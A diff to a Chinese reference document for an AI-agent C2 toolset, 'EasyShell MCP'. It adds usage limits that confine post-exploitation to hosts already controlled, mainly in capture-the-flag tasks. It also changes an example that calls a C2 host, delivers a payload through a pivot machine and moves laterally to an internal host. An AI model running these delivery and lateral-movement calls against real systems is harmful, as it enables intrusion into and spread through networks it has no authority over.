@@ -7,6 +7,10 @@ description: >-
 
 # EasyShell MCP 工具参考（easyshell-mcp）
 
+> **使用边界（先读）**：EasyShell / WebShell MCP 是**后渗透 C2 管理通道**，不是 ssh / nc / telnet / curl / 浏览器 / 端口扫描器，也不是“测试目标能否连上”的连接器。
+> 只有已取得真实控制权（命令执行 / 主机权限 / 应用或数据库权限，或已连接成功的真实 WebShell）且确需后渗透时才调用；开局侦察、Web/API 请求、PWN 远端交互、常规连接先用原生工具（http_send / curl / exec / pwntools 等）。
+> 会话类工具必须使用 `easyshell_list_clients` 返回的真实在线 UID / `webshell_connect` 返回的 `session_id`；不编造 UID、不反复上线/建监听；经典单点题拿到 Flag 或判题成功即停止后渗透动作。
+
 完整安装见 `easyshell-package/README.md`（支持 Cursor / Claude Code / Codex）。
 
 ## 工具名
@@ -371,7 +375,7 @@ easyshell_start_webdelivery("websocket://c2:443", "windows", "amd64", "8088")
 
 # 4.1 内网横向：子机连不到 TeamServer（只能到跳板机）→ 级联投递，别用一键上线/Web 投递
 easyshell_cascade_plan(parent_uid="<跳板机uid>", child_host="192.168.2.77")   # 只读预检
-out = easyshell_cascade_deliver(parent_uid="<跳板机uid>", os_name="windows")  # 建桥+中继+投递命令
+out = easyshell_cascade_deliver(parent_uid="<跳板机uid>", relay_ip="<父机在子机网段的IP>", os_name="windows")  # 建桥+中继+投递命令
 # → 把 out 里的命令丢到子机命令通道执行；随后 list_clients 出现 ParentUid=跳板机 的新会话
 easyshell_cascade_verify(uid="<子机uid>", target="127.0.0.1:445")            # 验链路
 # 只有需要本地文件时才 gen_payload(..., outbound_proxy="tcp://<跳板机>:10800")
